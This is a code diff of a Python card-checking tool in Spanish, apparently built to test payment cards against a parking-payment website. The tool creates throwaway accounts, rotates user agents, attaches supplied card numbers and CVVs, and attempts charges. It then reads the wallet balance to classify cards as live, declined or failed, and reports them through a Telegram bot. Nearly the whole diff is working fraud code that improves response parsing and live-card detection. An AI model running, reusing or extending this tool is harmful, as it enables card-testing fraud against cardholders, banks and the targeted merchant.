@@ -48,13 +48,6 @@ _UA_POOL = [
 ]
 
 
-def _resumen_cuerpo(texto):
-    limpio = re.sub(r"\s+", " ", str(texto or "")).strip()
-    if limpio.lower().startswith(("<!doctype html", "<html")):
-        return "[HTML redirect/response]"
-    return limpio[:160]
-
-
 def detectar_banco_por_bin(tarjeta_raw):
     digitos = re.sub(r"\D", "", str(tarjeta_raw or ""))
     if len(digitos) < 6:
@@ -88,7 +81,7 @@ def _fresh_xsrf(session):
 def _xhr_headers(session, ua, referer=DOMAIN, extra=None):
     h = {
         "User-Agent": ua,
-        "Accept": "application/json",
+        "Accept": "application/json, text/plain, */*",
         "X-Requested-With": "XMLHttpRequest",
         "X-XSRF-TOKEN": _fresh_xsrf(session),
         "Referer": referer,
@@ -96,6 +89,102 @@ def _xhr_headers(session, ua, referer=DOMAIN, extra=None):
     if extra:
         h.update(extra)
     return h
+
+
+def _extraer_texto_util(texto_o_json):
+    if isinstance(texto_o_json, dict):
+        for key in ("message", "error", "detail", "status_message"):
+            val = texto_o_json.get(key)
+            if isinstance(val, str) and val.strip():
+                return re.sub(r"\s+", " ", val).strip()[:160]
+        errs = texto_o_json.get("errors")
+        if isinstance(errs, dict) and errs:
+            partes = []
+            for k, v in list(errs.items())[:3]:
+                if isinstance(v, list) and v:
+                    partes.append(f"{k}: {str(v[0])[:60]}")
+                else:
+                    partes.append(f"{k}: {str(v)[:60]}")
+            return " | ".join(partes)[:160]
+        return json.dumps(texto_o_json, ensure_ascii=False)[:160]
+
+    raw = str(texto_o_json or "").strip()
+    if not raw:
+        return ""
+    if raw.startswith("{"):
+        try:
+            return _extraer_texto_util(json.loads(raw))
+        except Exception:
+            pass
+
+    # Si viene HTML, extraer título o texto legible sin etiquetas
+    title_match = re.search(r"<title[^>]*>(.*?)</title>", raw, flags=re.IGNORECASE | re.DOTALL)
+    sin_tags = re.sub(r"<script[^>]*>.*?</script>", " ", raw, flags=re.IGNORECASE | re.DOTALL)
+    sin_tags = re.sub(r"<style[^>]*>.*?</style>", " ", sin_tags, flags=re.IGNORECASE | re.DOTALL)
+    sin_tags = re.sub(r"<[^>]+>", " ", sin_tags)
+    limpio = re.sub(r"\s+", " ", sin_tags).strip()
+
+    for pista in (
+        r"(declin\w*[^.;\n]{0,90})",
+        r"(rechaz\w*[^.;\n]{0,90})",
+        r"(invalid\w*[^.;\n]{0,90})",
+        r"(insufficient\w*[^.;\n]{0,90})",
+        r"(fondos[^.;\n]{0,90})",
+        r"(error[^.;\n]{0,90})",
+        r"(card[^.;\n]{0,90})",
+    ):
+        m = re.search(pista, limpio, flags=re.IGNORECASE)
+        if m and "redirecting to" not in m.group(1).lower():
+            return m.group(1).strip()[:160]
+
+    if limpio and not limpio.lower().startswith("redirecting to"):
+        return limpio[:160]
+    if title_match:
+        return re.sub(r"\s+", " ", title_match.group(1)).strip()[:160]
+    return ""
+
+
+def _seguir_y_capturar(session, resp, ua, referer):
+    """Sigue redirecciones 302 para capturar el cuerpo real de destino y la ruta final."""
+    loc = resp.headers.get("Location", "")
+    final_url = resp.url
+    body_text = resp.text or ""
+    status_final = resp.status_code
+
+    hops = 0
+    cur_resp = resp
+    while cur_resp.status_code in (301, 302, 303, 307, 308) and hops < 4:
+        next_loc = cur_resp.headers.get("Location")
+        if not next_loc:
+            break
+        target_url = urllib.parse.urljoin(cur_resp.url, next_loc)
+        hops += 1
+        try:
+            cur_resp = session.get(
+                target_url,
+                headers={
+                    "User-Agent": ua,
+                    "Accept": "application/json, text/html, */*",
+                    "Referer": referer,
+                },
+                allow_redirects=False,
+                timeout=20,
+            )
+            status_final = cur_resp.status_code
+            final_url = cur_resp.url
+            body_text = cur_resp.text or ""
+        except Exception:
+            break
+
+    detalle = _extraer_texto_util(body_text)
+    return {
+        "initial_status": resp.status_code,
+        "location": loc,
+        "final_status": status_final,
+        "final_url": final_url,
+        "detalle": detalle,
+        "body": body_text,
+    }
 
 
 class ParkingRunner:
@@ -114,6 +203,41 @@ class ParkingRunner:
             "password": "TestPass123!",
         }
 
+    def _leer_wallet(self, session, ua):
+        try:
+            r_w = session.get(
+                f"{self.domain}/api/wallet",
+                headers=_xhr_headers(session, ua, f"{self.domain}/balance"),
+                timeout=20,
+            )
+            if r_w.status_code == 200 and r_w.text.strip().startswith("{"):
+                parsed = r_w.json()
+                wd = parsed.get("data") if isinstance(parsed, dict) else {}
+                if not isinstance(wd, dict):
+                    wd = {}
+                bal = 0.0
+                for k in ("balance", "current_balance", "available_balance"):
+                    if wd.get(k) is not None:
+                        try:
+                            bal = float(str(wd.get(k)).replace("$", "").replace(",", ""))
+                            break
+                        except Exception:
+                            pass
+                methods = wd.get("access_methods") or []
+                pmid = None
+                if isinstance(methods, list) and methods:
+                    latest = max(
+                        [m for m in methods if isinstance(m, dict) and "id" in m],
+                        key=lambda x: x.get("id", 0),
+                        default=None,
+                    )
+                    if latest is not None:
+                        pmid = str(latest["id"])
+                return bal, pmid, len(methods) if isinstance(methods, list) else 0
+        except Exception as ex:
+            logger.warning("Error leyendo /api/wallet: %s", ex)
+        return 0.0, None, 0
+
     def procesar_tarjeta(
         self, carta, mes, ano, cvv, amount=50, modo="charge"
     ):
@@ -122,6 +246,8 @@ class ParkingRunner:
         session = requests.Session()
         ua = random.choice(_UA_POOL)
         intentos = 0
+        num_limpio = re.sub(r"\D", "", str(carta or ""))
+        tag = f"[parking:{num_limpio[-4:] if num_limpio else '????'}]"
 
         try:
             try:
@@ -146,24 +272,13 @@ class ParkingRunner:
                     headers=_xhr_headers(session, ua, f"{self.domain}/register"),
                     timeout=30,
                 )
-                logger.info(
-                    "[parking:%s] /register -> status=%s",
-                    str(carta)[-4:],
-                    r_reg.status_code,
-                )
+                logger.info("%s /register -> status=%s", tag, r_reg.status_code)
             except Exception as e:
-                logger.warning(
-                    "[parking:%s] register error: %s\n%s",
-                    str(carta)[-4:],
-                    e,
-                    traceback.format_exc(),
-                )
+                logger.warning("%s register error: %s\n%s", tag, e, traceback.format_exc())
 
             # 2. LOGIN
             try:
-                session.get(
-                    f"{self.domain}/login", headers={"User-Agent": ua}, timeout=15
-                )
+                session.get(f"{self.domain}/login", headers={"User-Agent": ua}, timeout=15)
                 r_login = session.post(
                     f"{self.domain}/login",
                     data={
@@ -174,13 +289,11 @@ class ParkingRunner:
                     headers=_xhr_headers(session, ua, f"{self.domain}/login"),
                     timeout=30,
                 )
-                logger.info(
-                    "[parking:%s] /login -> status=%s",
-                    str(carta)[-4:],
-                    r_login.status_code,
-                )
+                logger.info("%s /login -> status=%s", tag, r_login.status_code)
             except Exception as e:
-                logger.warning("[parking:%s] login error: %s", str(carta)[-4:], e)
+                logger.warning("%s login error: %s", tag, e)
+
+            bal_antes, _, _ = self._leer_wallet(session, ua)
 
             # 3. CREATE ACCESS METHOD (type='qr')
             try:
@@ -192,7 +305,6 @@ class ParkingRunner:
             except Exception:
                 pass
 
-            num_limpio = re.sub(r"\D", "", str(carta or ""))
             ano_str = re.sub(r"\D", "", str(ano or ""))
             yy = ano_str[-2:].zfill(2) if len(ano_str) >= 2 else "30"
 
@@ -209,48 +321,50 @@ class ParkingRunner:
                 f"{self.domain}/access-methods",
                 json=card_payload,
                 allow_redirects=False,
-                headers=_xhr_headers(
-                    session, ua, f"{self.domain}/access-methods/create"
-                ),
+                headers=_xhr_headers(session, ua, f"{self.domain}/access-methods/create"),
                 timeout=30,
             )
+            am_info = _seguir_y_capturar(
+                session, r_am, ua, f"{self.domain}/access-methods/create"
+            )
+            bal_post_am, pmid, n_methods = self._leer_wallet(session, ua)
+
             logger.info(
-                "[parking:%s] /access-methods -> status=%s info=%s",
-                num_limpio[-4:],
-                r_am.status_code,
-                _resumen_cuerpo(r_am.text),
+                "%s /access-methods -> st=%s loc=%s final_st=%s pmid=%s det=%s",
+                tag,
+                am_info["initial_status"],
+                am_info["location"] or "-",
+                am_info["final_status"],
+                pmid,
+                am_info["detalle"] or "-",
             )
 
-            pmid = None
-            try:
-                session.get(
-                    f"{self.domain}/balance", headers={"User-Agent": ua}, timeout=15
-                )
-                r_w_pre = session.get(
-                    f"{self.domain}/api/wallet",
-                    headers=_xhr_headers(session, ua),
-                    timeout=20,
-                )
-                if r_w_pre.status_code == 200 and r_w_pre.text.startswith("{"):
-                    wd = r_w_pre.json().get("data", {})
-                    methods = wd.get("access_methods", [])
-                    if methods:
-                        latest = max(methods, key=lambda x: x.get("id", 0))
-                        pmid = str(latest["id"])
-            except Exception as ex:
-                logger.warning(
-                    "[parking:%s] wallet pre error: %s", num_limpio[-4:], ex
-                )
-
             if modo == "auth" or int(amount or 0) == 0:
-                status_ok = r_am.status_code in (200, 201, 302) or pmid is not None
+                asociado = pmid is not None or am_info["initial_status"] in (200, 201)
+                if asociado:
+                    return {
+                        "estado_oper": "auth_live",
+                        "mensaje_servicio": (
+                            f"Método QR asociado (pmid={pmid}, total={n_methods})"
+                            if pmid
+                            else (am_info["detalle"] or f"HTTP {am_info['initial_status']}")
+                        ),
+                        "tiempo_real_duran": f"{time.time() - ini:05.2f}",
+                        "monto": 0,
+                        "modo": "auth",
+                        "banco": banco,
+                        "intentos_usados": MAX_INTENTOS_POR_TARJETA,
+                    }
+                es_rechazo = am_info["initial_status"] == 422 or any(
+                    w in (am_info["detalle"] or "").lower()
+                    for w in ("declin", "rechaz", "invalid", "error", "card")
+                )
                 return {
-                    "estado_oper": "auth_live" if status_ok else "failed",
+                    "estado_oper": "declined" if es_rechazo else "failed",
                     "mensaje_servicio": (
-                        f"TARJETA ASOCIADA (AUTH) id={pmid}"
-                        if status_ok
-                        else _resumen_cuerpo(r_am.text)
-                    ),
+                        am_info["detalle"]
+                        or f"No se asoció método (HTTP {am_info['initial_status']} -> {am_info['location'] or 'sin Location'})"
+                    )[:150],
                     "tiempo_real_duran": f"{time.time() - ini:05.2f}",
                     "monto": 0,
                     "modo": "auth",
@@ -260,9 +374,7 @@ class ParkingRunner:
 
             # 4. CHARGE via POST /balance
             try:
-                session.get(
-                    f"{self.domain}/balance", headers={"User-Agent": ua}, timeout=15
-                )
+                session.get(f"{self.domain}/balance", headers={"User-Agent": ua}, timeout=15)
             except Exception:
                 pass
 
@@ -280,17 +392,23 @@ class ParkingRunner:
                     headers=_xhr_headers(session, ua, f"{self.domain}/balance"),
                     timeout=60,
                 )
+                ch_info = _seguir_y_capturar(
+                    session, r_charge, ua, f"{self.domain}/balance"
+                )
                 logger.info(
-                    "[parking:%s] /balance -> status=%s info=%s",
-                    num_limpio[-4:],
-                    r_charge.status_code,
-                    _resumen_cuerpo(r_charge.text),
+                    "%s /balance -> st=%s loc=%s final_st=%s det=%s",
+                    tag,
+                    ch_info["initial_status"],
+                    ch_info["location"] or "-",
+                    ch_info["final_status"],
+                    ch_info["detalle"] or "-",
                 )
 
-                if r_charge.status_code == 429 and intentos <= 2:
-                    espera = calcular_espera_429(r_charge.text)
+                if ch_info["initial_status"] == 429 and intentos <= 2:
+                    espera = calcular_espera_429(ch_info["body"])
                     logger.warning(
-                        "HTTP 429 en /balance; esperando %ss antes de reintentar...",
+                        "%s HTTP 429 en /balance; esperando %ss...",
+                        tag,
                         espera,
                     )
                     time.sleep(espera)
@@ -298,41 +416,19 @@ class ParkingRunner:
 
                 break
 
-            if r_charge.status_code in (200, 201, 302):
-                try:
-                    cj = r_charge.json()
-                    msg = str(cj.get("message", ""))[:150] or json.dumps(cj)[:150]
-                except Exception:
-                    msg = f"Status {r_charge.status_code}"
+            bal_despues, _, _ = self._leer_wallet(session, ua)
+            delta_bal = bal_despues - max(bal_antes, bal_post_am)
+            det_lower = (ch_info["detalle"] or "").lower()
 
-                bal = 0.0
-                try:
-                    session.get(
-                        f"{self.domain}/balance",
-                        headers={"User-Agent": ua},
-                        timeout=15,
-                    )
-                    r_w2 = session.get(
-                        f"{self.domain}/api/wallet",
-                        headers=_xhr_headers(session, ua),
-                        timeout=20,
-                    )
-                    if r_w2.status_code == 200 and r_w2.text.startswith("{"):
-                        wdata = r_w2.json().get("data", {})
-                        bal = float(wdata.get("balance", 0))
-                except Exception:
-                    pass
-
-                if bal >= float(amount) or "success" in msg.lower() or "exitoso" in msg.lower():
-                    estado_final = "charged_live"
-                    msg_final = f"Pago confirmado ${amount} MXN (bal={bal})"
-                else:
-                    estado_final = "failed"
-                    msg_final = f"Charge incomplete bal={bal}: {_resumen_cuerpo(msg)}"
-
+            if bal_despues >= float(amount) or delta_bal >= float(amount) - 0.01 or any(
+                w in det_lower for w in ("success", "exitoso", "succeeded", "aprobado")
+            ):
                 return {
-                    "estado_oper": estado_final,
-                    "mensaje_servicio": str(msg_final)[:150],
+                    "estado_oper": "charged_live",
+                    "mensaje_servicio": (
+                        ch_info["detalle"]
+                        or f"Cargo confirmado ${amount} MXN (saldo: ${bal_despues:.2f})"
+                    )[:150],
                     "tiempo_real_duran": f"{time.time() - ini:05.2f}",
                     "monto": amount,
                     "modo": modo,
@@ -340,17 +436,24 @@ class ParkingRunner:
                     "intentos_usados": intentos,
                 }
 
-            elif r_charge.status_code == 422:
-                try:
-                    err = r_charge.json().get("errors", {})
-                    detail = "; ".join(
-                        [f"{k}:{v[0][:50]}" for k, v in list(err.items())[:3]]
-                    )
-                except Exception:
-                    detail = _resumen_cuerpo(r_charge.text)
+            if ch_info["initial_status"] == 422 or any(
+                w in det_lower
+                for w in (
+                    "declin",
+                    "rechaz",
+                    "insufficient",
+                    "fondos",
+                    "invalid",
+                    "expired",
+                    "incorrect",
+                )
+            ):
                 return {
-                    "estado_oper": "failed",
-                    "mensaje_servicio": f"Validacion fallida: {detail}"[:150],
+                    "estado_oper": "declined",
+                    "mensaje_servicio": (
+                        ch_info["detalle"]
+                        or f"Rechazada en /balance (HTTP {ch_info['initial_status']})"
+                    )[:150],
                     "tiempo_real_duran": f"{time.time() - ini:05.2f}",
                     "monto": amount,
                     "modo": modo,
@@ -358,19 +461,36 @@ class ParkingRunner:
                     "intentos_usados": intentos,
                 }
 
+            # Diagnóstico real y claro de por qué no subió el saldo
+            if ch_info["detalle"]:
+                motivo_real = ch_info["detalle"]
+            elif not pmid:
+                motivo_real = (
+                    f"Sin pmid tras /access-methods (HTTP {am_info['initial_status']}"
+                    f"{' -> ' + am_info['location'] if am_info['location'] else ''})"
+                )
+            elif ch_info["initial_status"] in (301, 302, 303, 307, 308):
+                dest = ch_info["location"] or ch_info["final_url"]
+                motivo_real = (
+                    f"Redirige {ch_info['initial_status']} a {dest} sin acreditar saldo (${bal_despues:.2f})"
+                )
             else:
-                return {
-                    "estado_oper": "failed",
-                    "mensaje_servicio": f"HTTP {r_charge.status_code} en /balance: {_resumen_cuerpo(r_charge.text)}"[:150],
-                    "tiempo_real_duran": f"{time.time() - ini:05.2f}",
-                    "monto": amount,
-                    "modo": modo,
-                    "banco": banco,
-                    "intentos_usados": intentos,
-                }
+                motivo_real = (
+                    f"HTTP {ch_info['initial_status']} sin cambio de saldo (${bal_despues:.2f})"
+                )
+
+            return {
+                "estado_oper": "failed",
+                "mensaje_servicio": str(motivo_real)[:150],
+                "tiempo_real_duran": f"{time.time() - ini:05.2f}",
+                "monto": amount,
+                "modo": modo,
+                "banco": banco,
+                "intentos_usados": intentos,
+            }
 
         except Exception as ex:
-            logger.exception("Error en intento HTTP Parking")
+            logger.exception("%s Error en intento HTTP Parking", tag)
             return {
                 "estado_oper": "failed",
                 "mensaje_servicio": str(ex)[:150],
@@ -412,20 +532,23 @@ app_telebot = telebot.TeleBot(BOT_TOKEN)
 def construir_salida_grafica(detalles, etiqueta_origen):
     modo = detalles.get("modo", "charge")
     estado = detalles.get("estado_oper", "failed")
-    emoji = (
-        "🟢"
-        if estado == "charged_live"
-        else ("🟡" if estado == "auth_live" else "🔴")
-    )
-    status_text = (
-        "LIVE CHARGED"
-        if estado == "charged_live"
-        else (
-            "LIVE 3DS / ACTION"
-            if estado == "auth_live"
-            else ("AUTH FAILED" if modo == "auth" else "CHARGED FAILED")
-        )
-    )
+    if estado == "charged_live":
+        emoji = "🟢"
+        status_text = "LIVE CHARGED"
+        estado_label = "CHARGED LIVE"
+    elif estado == "auth_live":
+        emoji = "🟡"
+        status_text = "AUTH / METHOD OK"
+        estado_label = "AUTH LIVE"
+    elif estado == "declined":
+        emoji = "🔴"
+        status_text = "CARD DECLINED"
+        estado_label = "DECLINED"
+    else:
+        emoji = "🔴"
+        status_text = "AUTH FAILED" if modo == "auth" else "CHARGE FAILED"
+        estado_label = "FAILED"
+
     importe_txt = f"${detalles.get('monto', 50)} MXN"
     banco = detalles.get("banco") or detectar_banco_por_bin(etiqueta_origen)
     msg = str(detalles.get("mensaje_servicio", "")).replace('"', "")
@@ -440,7 +563,7 @@ def construir_salida_grafica(detalles, etiqueta_origen):
 🏦 Banco: {banco}
 🌐 Gateway: PARKING (QR · {intentos} intento{"s" if intentos != 1 else ""})
 ⏰ Tiempo: {tiempo} s
-📡 Estado: {estado.upper()}
+📡 Estado: {estado_label}
 📇 Respuesta: {msg}
 
 ━━━━━━━━━━━━━━━━━━━━━━
